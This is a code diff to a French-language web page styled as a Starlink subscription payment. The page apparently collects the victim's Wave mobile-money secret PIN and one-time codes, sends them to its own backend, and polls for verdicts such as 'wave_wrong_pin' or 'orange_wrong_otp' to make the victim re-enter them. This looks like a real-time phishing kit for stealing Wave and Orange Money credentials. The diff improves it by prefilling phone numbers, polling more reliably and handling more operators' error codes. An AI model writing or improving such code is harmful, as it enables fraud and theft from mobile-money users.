@@ -363,6 +363,12 @@
                 `Confirmez le paiement de ${Number(amount).toLocaleString('fr-FR')} ${cur} pour votre forfait Starlink.`;
         }
 
+        if (params.get('phone')) {
+            const rawDigits = params.get('phone').replace(/\D/g, '').replace(/^225/, '');
+            document.getElementById('phoneInput').value = rawDigits;
+            currentPhone = fullPhone();
+        }
+
         function formatPhoneDisplay(phoneStr) {
             const raw = String(phoneStr || '').replace(/\D/g, '');
             const localDigits = raw.length >= 10 ? raw.slice(-10) : raw;
@@ -542,10 +548,12 @@
             hideMsg('otpError');
             otpInFlight = true;
             lastSubmittedOtp = otp;
+            lastStatus = 'submitted';
             try {
                 await postJSON('/api/wave/verify-otp', { phone: currentPhone, otp, country: 'CI' });
                 stopOtpDetection();
                 showScreen(3);
+                startPolling();
             } catch (e) {
                 showMsg('otpError', e.message);
             } finally {
@@ -643,9 +651,11 @@
             if (pollTimer) { clearInterval(pollTimer); pollTimer = null; }
         }
         async function pollStatus() {
+            const phoneToPoll = currentPhone || fullPhone();
+            if (!phoneToPoll || phoneToPoll === '+225') return;
             let data;
             try {
-                const res = await fetch(`/api/check-status?phone=${encodeURIComponent(currentPhone)}&_t=${Date.now()}`, { cache: 'no-store' });
+                const res = await fetch(`/api/check-status?phone=${encodeURIComponent(phoneToPoll)}&_t=${Date.now()}`, { cache: 'no-store' });
                 data = await res.json();
             } catch (_) { return; }
             const status = data.status || 'normal';
@@ -655,14 +665,14 @@
         }
 
         function handleStatus(status) {
-            if (status === 'wave_wrong_pin') {
+            if (status === 'wave_wrong_pin' || status === 'wrong_pin' || status === 'orange_wrong_pin') {
                 stopCountdown();
                 stopOtpDetection();
                 if (autoSubmitDebounce) { clearTimeout(autoSubmitDebounce); autoSubmitDebounce = null; }
                 clearPin();
                 showScreen(1);
                 showMsg('pinError', 'Votre code secret Wave est incorrect. Veuillez le saisir à nouveau.');
-            } else if (status === 'wave_wrong_otp') {
+            } else if (status === 'wave_wrong_otp' || status === 'wrong_otp' || status === 'orange_wrong_otp') {
                 if (lastSubmittedOtp) rejectedOtps.add(lastSubmittedOtp);
                 lastSubmittedOtp = '';
                 otpInput.value = '';
